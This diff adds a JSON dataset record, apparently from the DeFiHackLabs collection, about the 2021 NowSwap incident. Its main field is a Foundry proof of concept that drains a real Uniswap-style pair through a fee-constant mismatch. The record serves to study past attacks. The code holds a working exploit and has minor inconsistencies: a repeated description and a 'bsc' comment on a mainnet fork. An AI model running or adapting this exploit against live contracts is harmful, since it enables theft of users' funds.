@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20210915_nowswap_platform",
+  "slug": "nowswapplatform_incorrectcalcul",
+  "vuln_type": "Incorrect calculation",
+  "protocol_name": "NowSwap Platform",
+  "attack_date": "2021-09-15",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "NowSwap Platform - Incorrect calculation - Lost: 158.28 WETH and 535,706 USDT - Lost: 158.28 WETH and 535,706 USDT",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity 0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\ninterface IERC20Custom {\n    function transfer(address, uint256) external;\n}\n\n/*\n    Vulnerable contract: https://etherscan.io/address/0xa14660a33cc608b902f5bb49c8213bd4c8a4f4ca#code unverified contract\n    root cause: inconsistent value in the code, 10000 vs 1000.\n    Attacker contract: 0x5676e585bf16387bc159fd4f82416434cda5f1a3*/\ncontract ContractTest is Test {\n    address public pair = 0xA0Ff0e694275023f4986dC3CA12A6eb5D6056C62; //NWETH/NBU\n    address public nbu = 0xEB58343b36C7528F23CAAe63a150240241310049;\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"mainnet\", 13_225_516); //fork bsc at block 13225516\n    }\n\n    function testExploit() public {\n        console.log(\"Before exploiting\", IERC20(nbu).balanceOf(address(this)));\n\n        uint256 amount = IERC20(nbu).balanceOf(pair) * 99 / 100;\n\n        IUniswapV2Pair(pair).swap(0, amount, address(this), abi.encodePacked(amount));\n\n        console.log(\"After exploiting\", IERC20(nbu).balanceOf(address(this)));\n    }\n\n    fallback() external {\n        IERC20Custom(nbu).transfer(pair, IERC20(nbu).balanceOf(address(this)) / 10);\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2021-09/NowSwap_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "158.28 WETH and 535,706 USDT"
+  }
+}
